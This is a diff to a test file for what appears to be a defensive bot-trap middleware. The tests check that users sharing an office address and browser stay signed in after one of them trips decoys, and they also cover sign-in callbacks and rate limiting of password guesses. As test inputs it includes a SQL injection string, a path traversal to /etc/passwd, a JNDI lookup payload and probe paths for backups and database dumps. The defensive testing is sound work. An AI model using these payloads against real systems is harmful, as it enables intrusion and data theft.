@@ -8,6 +8,7 @@ import { withMaze } from "../src/cloudflare.js";
 import { createMaze, type MazeContext, type MazeOptions, type Pack } from "../src/core.js";
 import { strangersHeaders } from "../src/inner.js";
 import { markNames } from "../src/marks.js";
+import { LOOKED_AT } from "../src/sent.js";
 import { ENDPOINT, nameOf, OTHER_TRICKS, pack, SITE_KEY, visit } from "./helpers.js";
 
 type Said = Record<string, string>;
@@ -29,6 +30,7 @@ interface Told {
     tripped: string[];
     shown?: string[];
     login?: string;
+    letIn?: boolean;
 }
 interface Held {
     until: number;
@@ -64,6 +66,9 @@ function service({ knows = true, says = (list: Pack): object => list } = {}) {
                 const before: Held = held.get(said.visitor) ?? { until: 0, isOpen: false, isLight: true };
                 const isOpen = before.isOpen || (!isLight && (said.shown === undefined || said.tripped.some((sign) => COUNTED.includes(sign))));
                 held.set(said.visitor, { until: clock.at + 60 * 60_000, isLight: isLight && before.isLight, isOpen, shown: isLight ? before.shown : new Set([...(before.shown ?? []), ...(said.shown ?? [])]) });
+            }
+            if (said.letIn === true && held.get(said.visitor)?.isLight === true) {
+                held.delete(said.visitor);
             }
             if (said.held && said.login !== undefined && said.tripped.some((sign) => sign !== "marked")) {
                 logins.add(said.login);
@@ -115,25 +120,38 @@ interface Kind {
     isToken?: boolean;
     /** Whether a login is good for one answer, that brings the next one with it: the one before is worth nothing from then on. */
     isSpent?: boolean;
+    /** Whether whoever is not signed in is given another guest's session with every answer, in the very cookie that a login stands in. */
+    hasGuests?: boolean;
+    /** Whether whoever signs in goes on with the number that they had as a guest, and is handed nothing new. */
+    isKeptNumber?: boolean;
+    /** Addresses where there is nothing, for whoever asks. */
+    gone?: string[];
     /** Whether whoever comes without a cookie is sent on to where they get one first. */
     hasDoor?: boolean;
+    /** Whether whoever is not signed in is sent to where one signs in, wherever they go: nobody can tell then what there is. */
+    isWalled?: boolean;
     /** Whether the website says of every answer that anything on the way may keep it for everybody. */
     isKept?: boolean;
     its?: ReturnType<typeof service>;
     copies?: number;
     options?: Partial<MazeOptions>;
     /** Where the website sends whoever is not signed in. */
-    signsInAt?: string;
+    signsInAt?: string | (() => string);
 }
 
+/** Where somebody comes back to who signed in at somebody else's website, or by a link in a mail. */
+const COMES_BACK_TO = ["/auth/callback", "/saml/acs", "/signin-oidc", "/verify", "/start"];
+const ELSEWHERE: Said = { "sec-fetch-site": "cross-site" };
+
 /** A website that runs in so many copies. It has its people sign in with a name and a password, gives nothing to anybody else at "/account" and "/api/me", and a number of their own to whoever comes without one. */
-function website({ isRolling = false, isToken = false, isSpent = false, hasDoor = false, isKept = false, options = {}, signsInAt = "/login", its = service(), copies = COPIES.length, worker = (options, origin) => withMaze({ ...options, origin }) }: Kind = {}) {
+function website({ isRolling = false, isToken = false, isSpent = false, hasGuests = false, isKeptNumber = false, gone = [], hasDoor = false, isWalled = false, isKept = false, options = {}, signsInAt = "/login", its = service(), copies = COPIES.length, worker = (options, origin) => withMaze({ ...options, origin }) }: Kind = {}) {
     const { clock } = its;
     const sessions = new Map<string, string>();
     /** What got as far as the website from somebody: whom it took them for, or what they showed for a login where it took it for nothing. */
     const [came, forNothing] = [[] as string[], [] as string[]];
     /** All that it was asked, by whomever. */
     const asked: string[] = [];
+    const sendsTo = () => (typeof signsInAt === "string" ? signsInAt : signsInAt());
     const cookieIn = (request: Request, name: string) => new RegExp(`(?:^|;\\s*)${name}=([^;]+)`).exec(request.headers.get("cookie") ?? "")?.[1];
     async function origin(request: Request): Promise<Response> {
         const [{ pathname }, session] = [new URL(request.url), isToken ? request.headers.get("authorization")?.replace("Bearer ", "") : cookieIn(request, "session")];
@@ -151,15 +169,29 @@ function website({ isRolling = false, isToken = false, isSpent = false, hasDoor 
         if (hasDoor && cookieIn(request, "visit") === undefined && pathname !== "/login") {
             return said(302, "", pathname);
         }
+        const signsIn = (name: string, to = "/account") => {
+            const next = isKeptNumber && session !== undefined ? session : draw();
+            sessions.set(next, name);
+            if (next !== session) {
+                sets("session", next);
+            }
+            return said(303, "", to);
+        };
         if (pathname === "/login" && request.method === "POST") {
             const sent = new URLSearchParams(await request.text());
-            if (sent.get("password") !== "right") {
-                return said(401, "wrong");
-            }
-            const next = draw();
-            sessions.set(next, String(sent.get("user")));
-            sets("session", next);
-            return said(303, "", "/account");
+            return sent.get("password") !== "right" ? said(401, "wrong") : signsIn(String(sent.get("user")));
+        }
+        if (COMES_BACK_TO.includes(pathname)) {
+            const sent = request.method === "POST" ? new URLSearchParams(await request.text()) : new URL(request.url).searchParams;
+            const name = /^right-for-([\w-]+)/.exec(sent.get("code") ?? sent.get("SAMLResponse") ?? sent.get("token") ?? "")?.[1];
+            // Many a website is one page: whoever comes back to it is sent on to it, without what proved it.
+            return name === undefined ? said(400, "try again") : signsIn(name, pathname === "/start" ? pathname : undefined);
+        }
+        if (isWalled && who === undefined && pathname !== "/login") {
+            return said(302, "", sendsTo());
+        }
+        if (who === undefined && hasGuests) {
+            sets("session", draw());
         }
         if (who !== undefined && (isRolling || isSpent)) {
             const next = draw();
@@ -168,6 +200,12 @@ function website({ isRolling = false, isToken = false, isSpent = false, hasDoor 
             }
             sessions.set(next, who);
             sets("session", next);
+        }
+        if (gone.includes(pathname)) {
+            return said(404, "nothing here");
+        }
+        if (pathname === "/file") {
+            return said(302, "", who === undefined ? sendsTo() : "https://storage.example.net/file-of-theirs");
         }
         if (pathname === "/broken") {
             if (who === undefined) {
@@ -186,7 +224,7 @@ function website({ isRolling = false, isToken = false, isSpent = false, hasDoor 
         }
         if (pathname === "/closed" || pathname === "/account" || pathname === "/mine") {
             if (who === undefined) {
-                return said(302, "", signsInAt);
+                return said(302, "", sendsTo());
             }
             if (pathname === "/closed") {
                 return said(403, "not yours");
@@ -259,6 +297,17 @@ function website({ isRolling = false, isToken = false, isSpent = false, hasDoor 
 }
 const EVERYWHERE = (who: string) => COPIES.map(() => who);
 
+type Somebody = ReturnType<ReturnType<typeof website>["somebody"]>;
+/** How people sign in: with a password, at their company's or at Google, which has their browser open an address or send a form, and by a link in a mail. */
+const WAYS_IN: [string, (one: Somebody, copy: number, name: string) => Promise<unknown>][] = [
+    ["a password", (one, copy, name) => one.signsIn(copy, name)],
+    ["a code in the address", (one, copy, name) => one.asks(copy, `/auth/callback?code=right-for-${name}&state=x`, undefined, ELSEWHERE)],
+    ["a form of the company's own website", (one, copy, name) => one.asks(copy, "/saml/acs", `SAMLResponse=right-for-${name}&RelayState=x`, ELSEWHERE)],
+    ["a code in a form", (one, copy, name) => one.asks(copy, "/signin-oidc", `code=right-for-${name}&state=x`, ELSEWHERE)],
+    ["a link in a mail", (one, copy, name) => one.asks(copy, `/verify?token=right-for-${name}`, undefined, { "sec-fetch-site": "none" })],
+    ["a code at a page of any name", (one, copy, name) => one.asks(copy, `/start?code=right-for-${name}&state=Wd3Yb8Nc`, undefined, ELSEWHERE)],
+];
+
 describe("a colleague with the very same browser at the same address", () => {
     it.each([
         ["that keeps to one login", {}],
@@ -275,6 +324,56 @@ describe("a colleague with the very same browser at the same address", () => {
             expect(await ana.isSeenAs()).toEqual(EVERYWHERE("ana"));
             expect(await luis.isSeenAs()).toEqual(EVERYWHERE("a stranger"));
         }
+    });
+
+    // Whoever is signed in gets the website's own answer at an address of the maze's, and another login with it where the website renews that every time. Whoever is not gets the maze's. However it
+    // went, it has to be told what was shown with it, and in a way that is still true with the next request.
+    const [GIVEN, LISTED] = [["/old-admin/", "/backup.zip", "/our-notes/"], ["/db.sql", "/docker-compose.yml", "/old-site.tar"]];
+    const LONG = ["1 union select 1,2,3--", "../../../../etc/passwd", "${jndi:ldap://x.example/a}"].map((trick) => `/message?text=${"so ".repeat(LOOKED_AT / 3)}&email=${encodeURIComponent(trick)}`);
+    const between = (addresses: string[]) => addresses.flatMap((address) => ["/account", address]);
+    describe.each([
+        ["three tricks", TRICKS],
+        ["three addresses that the owner gave", GIVEN],
+        ["three addresses on the service's list", LISTED],
+        ["a trick and two addresses", [TRICKS[1], GIVEN[0], LISTED[0]]],
+        ["two addresses and a trick", [GIVEN[0], LISTED[0], TRICKS[1]]],
+        ["one address after the other", [...GIVEN, ...LISTED]],
+        ["three tricks at the end of something long", LONG],
+        ["tricks, with the website's own pages between them", between(TRICKS)],
+        ["addresses, with the website's own pages between them", between([...GIVEN, LISTED[0]])],
+        ["tricks at the end of something long, with the website's own pages between them", between(LONG)],
+    ])("whatever the other one was caught at: %s", (_, did) => {
+        it.each([
+            ["keeps to one login", {}],
+            ["renews it with every answer", { isRolling: true }],
+            ["renews it, and takes no older one", { isSpent: true }],
+            ["goes by a token", { isToken: true }],
+        ] as [string, Kind][])("stays signed in where the website %s", async (_, kind) => {
+            for (const isIn of [true, false]) {
+                for (const order of [COPIES, [...COPIES].reverse()]) {
+                    const { signedIn, somebody, settles, its } = website({ ...kind, gone: [...GIVEN, ...LISTED], options: { decoys: GIVEN }, its: service({ says: (list) => ({ ...list, traps: LISTED }) }) });
+                    await settles();
+                    const [ana, luis] = [signedIn("ana"), isIn ? signedIn("luis") : somebody(OFFICE)];
+                    for (const address of did) {
+                        const [path, body] = address.startsWith("/message?") ? address.split("?") : [address];
+                        await luis.asks(0, path, body);
+                    }
+                    const isIns = async (one: typeof ana) => {
+                        const all: boolean[] = [];
+                        for (const copy of order) {
+                            all.push((await one.asks(copy, kind.isToken ? "/api/me" : "/account")).status === 200);
+                        }
+                        return all;
+                    };
+                    const when = `the other one ${isIn ? "signed in" : "a stranger"}, copies ${order}`;
+                    expect(await isIns(ana), `from the first moment, ${when}`).toEqual([true, true, true]);
+                    await settles();
+                    expect(its.held.has(OFFICES_CHROME), "all of them know the name").toBe(true);
+                    expect(await isIns(ana), when).toEqual([true, true, true]);
+                    expect(await isIns(luis), when).toEqual([false, false, false]);
+                }
+            }
+        });
     });
 
     it("is signed in from the first moment at the copy that caught the other one, which knows at once what was shown", async () => {
@@ -445,6 +544,120 @@ describe("a colleague with the very same browser at the same address", () => {
     });
 });
 
+describe("a morning in an office where somebody was caught, and everybody has the very same browser", () => {
+    const KINDS: [string, Kind][] = [
+        ["hands out a number only then", {}],
+        ["gives every guest one", { hasGuests: true }],
+        ["has whoever signs in go on with their number as a guest", { hasGuests: true, isKeptNumber: true }],
+        ["hands out another login with every answer", { isRolling: true }],
+    ];
+    describe.each(KINDS)("at a website that %s", (_, kind) => {
+        it.each(WAYS_IN)("lets fourteen of them sign in one after the other, each with %s, and not the one who did it", async (by, comes) => {
+            const { somebody, signedIn, settles } = website(kind);
+            await settles();
+            const luis = signedIn("luis");
+            await luis.hunts(0);
+            await settles();
+            for (let nth = 0; nth < 14; nth++) {
+                const [one, name, copy] = [somebody(OFFICE), `p${nth}`, nth % COPIES.length];
+                await one.asks(copy, "/");
+                await comes(one, copy, name);
+                expect((await one.asks(copy, "/account", undefined, ELSEWHERE)).text, `${name}, where they land`).toBe(name);
+                expect(await one.isSeenAs(), `${name}, at copy ${copy}`).toEqual(EVERYWHERE(name));
+                await one.asks(copy, "/account");
+                expect((await one.asks(copy, "/message", "text=Hello")).text).toBe(`${name} says text=Hello`);
+            }
+            // With a password the copy that caught them lets them sign in anew, as ever: whoever sits down next at that computer has the mark as well.
+            for (const copy of COPIES.filter((copy) => copy > 0 || by !== "a password")) {
+                await comes(luis, copy, "luis");
+                expect(await luis.isSeenAs(), `with the mark, at copy ${copy}`).toEqual(EVERYWHERE("a stranger"));
+            }
+        });
+    });
+
+    it("gives whoever did it nothing for a word behind an address, with the mark and without", async () => {
+        for (const kind of [{}, { hasGuests: true }]) {
+            const { somebody, signedIn, settles, came } = website(kind);
+            await settles();
+            const luis = signedIn("luis");
+            const thief = somebody(OFFICE, CHROME, new Map(luis.jar));
+            await luis.hunts(0);
+            await settles();
+            const before = came.length;
+            for (const path of ["/auth/session?key=aaaaaaaaaaaa", "/verify/me?token=aaaaaaaaaaaa", "/account?code=aaaaaaaaaaaa", "/oauth/userinfo?signature=aaaaaaaaaaaa"]) {
+                for (const copy of COPIES) {
+                    for (const [who, one] of [["with the mark", luis], ["without", thief]] as const) {
+                        expect((await one.asks(copy, path)).text, `${path} ${who}`).not.toContain("luis");
+                        expect((await one.asks(copy, path, undefined, ELSEWHERE)).text, `${path} ${who}, from elsewhere`).not.toContain("luis");
+                    }
+                }
+            }
+            expect(came.slice(before)).toEqual([]);
+        }
+    });
+
+    it("gives whoever guesses passwords no more tries than anybody else has, also with a login of their own to put in between", async () => {
+        const { somebody, signedIn, settles, clock, asked } = website();
+        await settles();
+        await signedIn("luis").hunts(0);
+        await settles();
+        const guesses = async (isInBetween: boolean) => {
+            const before = asked.filter((one) => one === "POST /login").length;
+            for (let nth = 0; nth < 300; nth++) {
+                clock.at += 11_000 - 20;
+                await somebody(OFFICE).signsIn(1, isInBetween && nth % 3 === 2 ? "luis" : "customer", isInBetween && nth % 3 === 2 ? "right" : `guess-${nth}`);
+            }
+            return asked.filter((one) => one === "POST /login").length - before;
+        };
+        // The website is asked once more what it says to a wrong one, so that whoever has no try left is told the same.
+        expect(await guesses(false)).toBeLessThan(10);
+        expect(await guesses(true), "forty times two, and those that were right").toBeLessThan(140);
+    });
+
+    it("lets a colleague sign in who opened the portal's own page for its staff before, right after somebody was caught", async () => {
+        // The owner put it on the list. Whoever is not signed in is sent on to sign in there, as everywhere: the plugin can't tell that it is their own.
+        const ADMINS = "/closed";
+        for (const copy of COPIES) {
+            const { somebody, signedIn, settles } = website({ isWalled: true, options: { decoys: [ADMINS], tripwires: ["/old-export/"] }, its: service({ says: (list) => ({ ...list, traps: [ADMINS] }) }) });
+            await settles();
+            const luis = signedIn("luis");
+            // Two odd things, and then a trap: one more that is odd would be the third of somebody's.
+            for (const path of [TRICKS[0], TRICKS[1], "/old-export/"]) {
+                await luis.asks(0, path);
+            }
+            await settles();
+            const ana = somebody(OFFICE);
+            // From a bookmark.
+            await ana.asks(0, ADMINS, undefined, { "sec-fetch-site": "none" });
+            expect([...ana.jar.keys()].filter((name) => MARKS.includes(name))).toEqual([]);
+            expect(await ana.signsIn(copy, "ana"), `at copy ${copy}`).toBe(303);
+            expect(await ana.isSeenAs()).toEqual(EVERYWHERE("ana"));
+            expect(await luis.isSeenAs()).toEqual(EVERYWHERE("a stranger"));
+        }
+    });
+
+    it("lets everybody go by the first sign-in that is right, where the website only refused somebody too often, and tells the service whom", async () => {
+        for (const [way, comes] of WAYS_IN) {
+            const gone = [..."abcdefghijklmnopqrst"].map((letter) => `/api/${letter.repeat(3)}-part`);
+            const { somebody, signedIn, settles, its } = website({ gone });
+            await settles();
+            const eve = signedIn("eve");
+            for (const address of gone) {
+                await eve.asks(0, address);
+            }
+            await settles();
+            expect(its.held.get(OFFICES_CHROME)?.isLight, way).toBe(true);
+            const ana = somebody(OFFICE);
+            await comes(ana, 1, "ana");
+            expect((await ana.asks(1, "/account", undefined, ELSEWHERE)).text, way).toBe("ana");
+            expect(its.held.has(OFFICES_CHROME), `${way}: the browser itself, by whatever name it came`).toBe(false);
+            await settles();
+            expect(await ana.isSeenAs(), way).toEqual(EVERYWHERE("ana"));
+            expect((await somebody(OFFICE).asks(2, "/message", "text=Hello")).text, way).toBe("a stranger says text=Hello");
+        }
+    });
+});
+
 describe("what the website says to a login that may be a colleague's", () => {
     it("is asked for by all that a page of theirs asks for at once, and none of it is refused", async () => {
         const { signedIn, settles, workers } = website();
@@ -457,16 +670,22 @@ describe("what the website says to a login that may be a colleague's", () => {
         expect(all.map(({ status }) => status)).toEqual(Array(30).fill(200));
     });
 
-    it("is asked for by what a browser fetches ahead as well, and by nothing that another website has it ask for", async () => {
+    it.each([
+        ["a page of the website's own has the browser fetch ahead", { "sec-purpose": "prefetch;prerender" }],
+        ["a link in a mail or on the intranet opens", ELSEWHERE],
+        ["a page elsewhere shows in a frame", { ...ELSEWHERE, "sec-fetch-dest": "iframe" }],
+        ["a script of a sister website asks for", { "sec-fetch-site": "same-site", "sec-fetch-mode": "cors", "sec-fetch-dest": "empty" }],
+    ] as [string, Said][])("is asked for by what %s, too: they would be logged out there", async (_, how) => {
         const { signedIn, settles } = website();
         await settles();
-        const ana = signedIn("ana");
-        await signedIn("luis").hunts(0);
+        const [ana, luis] = [signedIn("ana"), signedIn("luis")];
+        await luis.hunts(0);
         await settles();
-        const ahead = { "sec-purpose": "prefetch;prerender" };
-        expect((await ana.asks(1, "/account", undefined, { ...ahead, "sec-fetch-site": "cross-site" })).text).not.toBe("ana");
-        expect((await ana.asks(1, "/account", undefined, ahead)).text).toBe("ana");
-        expect((await ana.asks(1, "/", undefined, ahead)).text).toBe("ana");
+        for (const copy of COPIES) {
+            expect((await ana.asks(copy, "/account", undefined, how)).text).toBe("ana");
+            expect((await ana.asks(copy, "/", undefined, how)).text).toBe("ana");
+            expect((await luis.asks(copy, "/account", undefined, how)).text).not.toBe("luis");
+        }
     });
 
     it("is asked for a few made-up ones in an hour and no more, also where they all come at once", async () => {
@@ -477,6 +696,84 @@ describe("what the website says to a login that may be a colleague's", () => {
         const all = await Promise.all(Array.from({ length: 200 }, () => workers[1].fetch(visit("/api/me", { ...CHROME, cookie: `session=${draw()}`, "cf-connecting-ip": OFFICE }), {}, { waitUntil: () => undefined })));
         expect(all.map(({ status }) => status)).toEqual(Array(200).fill(401));
         expect(forNothing.length).toBeLessThanOrEqual(50);
+    });
+
+    it.each([
+        ["whose script asks, and is refused", "/api/me", { "sec-fetch-mode": "cors", "sec-fetch-dest": "empty" }, 401],
+        // Whoever signs in at Microsoft or Google is given a number for it, and that is another each time.
+        ["that loads itself anew, and is sent on to sign in somewhere else", "/account", { "sec-fetch-mode": "navigate", "sec-fetch-dest": "document" }, 302],
+    ] as [string, string, Said, number][])("is asked for though somebody left a tab open that shows another guest's cookie every half minute, %s", async (_, path, how, status) => {
+        const { signedIn, somebody, settles, clock, forNothing } = website({ hasGuests: true, signsInAt: () => `https://login.elsewhere.example/authorize?state=${draw()}` });
+        await settles();
+        const colleagues = Array.from({ length: 12 }, (_, at) => signedIn(`colleague-${at}`));
+        await signedIn("luis").hunts(0);
+        await settles();
+        const tab = somebody(OFFICE, CHROME, new Map([["session", draw()], ["visit", draw()]]));
+        const before = forNothing.length;
+        for (let time = 0; time < 60; time++) {
+            clock.at += 30_000;
+            expect((await tab.asks(1, path, undefined, how)).status).toBe(status);
+        }
+        expect(forNothing.length - before, "it is tried a few times, as anybody is, and no more").toBeLessThanOrEqual(9);
+        for (const [at, one] of colleagues.entries()) {
+            expect((await one.asks(1, "/account")).text).toBe(`colleague-${at}`);
+        }
+    });
+
+    it("costs nobody their login where it leads to a file that lies with somebody else, and the next login came with that", async () => {
+        const { signedIn, settles } = website({ isRolling: true });
+        await settles();
+        const [ana, luis] = [signedIn("ana"), signedIn("luis")];
+        await luis.hunts(0);
+        await settles();
+        expect((await ana.asks(1, "/file")).status).toBe(302);
+        for (let time = 0; time < 12; time++) {
+            expect((await ana.asks(1, "/account")).text).toBe("ana");
+        }
+    });
+
+    it("is asked for at an address that stands on the owner's list as well, before anything there is the maze's", async () => {
+        // One list for many websites, and this one has a page there.
+        const { signedIn, settles, its } = website({ options: { decoys: ["/account", "/mine", "/closed"] } });
+        await settles();
+        const [ana, luis] = [signedIn("ana"), signedIn("luis")];
+        await luis.hunts(0);
+        await settles();
+        const before = its.told.length;
+        for (const copy of [1, 2, 0]) {
+            expect((await ana.asks(copy, "/account")).text, `copy ${copy}`).toBe("ana");
+            expect((await luis.asks(copy, "/account")).text).not.toBe("luis");
+        }
+        expect(its.told.slice(before).filter(({ shown = [], tripped }) => tripped.includes("bait") && shown.length > 0).length, "none of it is held against her").toBeLessThanOrEqual(3);
+    });
+
+    it("is asked for in an office that has Internet Explorer show the pages, too", async () => {
+        const EXPLORER: Said = { "user-agent": "Mozilla/5.0 (Windows NT 10.0; WOW64; Trident/7.0; rv:11.0) like Gecko", "accept-language": "en-GB" };
+        const { signedIn, settles } = website();
+        await settles();
+        const [ana, ida, luis] = ["ana", "ida", "luis"].map((who) => signedIn(who, {}, OFFICE, EXPLORER));
+        await luis.hunts(0);
+        await settles();
+        for (let round = 0; round < 3; round++) {
+            expect([await ana.isSeenAs(), await ida.isSeenAs(), await luis.isSeenAs()]).toEqual([EVERYWHERE("ana"), EVERYWHERE("ida"), EVERYWHERE("a stranger")]);
+        }
+    });
+
+    it("is asked for though a mark of ours may be called what the website calls its login", async () => {
+        let siteKey = "";
+        for (let nth = 0; siteKey === "" && nth < 5000; nth++) {
+            siteKey = (await markNames(`cd_called-${nth}`)).includes("session") ? `cd_called-${nth}` : "";
+        }
+        expect(siteKey).not.toBe("");
+        for (const options of [{ siteKey }, { siteKey, loginCookies: ["session"] }]) {
+            const { signedIn, settles } = website({ options });
+            await settles();
+            const [ana, luis] = [signedIn("ana"), signedIn("luis")];
+            await luis.hunts(0);
+            await settles();
+            expect(await ana.isSeenAs(), JSON.stringify(options)).toEqual(EVERYWHERE("ana"));
+            expect(await luis.isSeenAs()).toEqual(EVERYWHERE("a stranger"));
+        }
     });
 
     it("is what a stranger is told where the website breaks off", async () => {
@@ -960,5 +1257,19 @@ describe("what is told of that", () => {
             expect(await luis.isSeenAs(), JSON.stringify(shown)).toEqual(EVERYWHERE("a stranger"));
             expect((await ana.isSeenAs()).slice(1), JSON.stringify(shown)).toEqual(["a stranger", "a stranger"]);
         }
+    });
+});
+
+describe("somebody who is signed in, with an old bookmark to an address on the owner's list", () => {
+    it.each([["hands out another login with every answer, and forgets the last one", { isSpent: true }], ["keeps to one", {}]] as [string, Kind][])("sees the website's own answer and stays signed in, where it %s", async (_, kind) => {
+        const { signedIn, settles, its } = website({ ...kind, gone: ["/old-admin/", "/backup.zip"], options: { decoys: ["/old-admin/", "/backup.zip"] } });
+        await settles();
+        const ana = signedIn("ana");
+        expect((await ana.asks(0, "/account")).text).toBe("ana");
+        const before = its.told.length;
+        const opened = await ana.asks(0, "/old-admin/", undefined, { "sec-fetch-mode": "navigate", "sec-fetch-dest": "document" });
+        expect([opened.status, opened.text]).toEqual([404, "nothing here"]);
+        expect((await ana.asks(0, "/account")).text, "the login that came with it is there").toBe("ana");
+        expect(its.told.slice(before).map(({ tripped }) => tripped), "its owner sees that somebody went there").toEqual([["bait"]]);
     });
 });
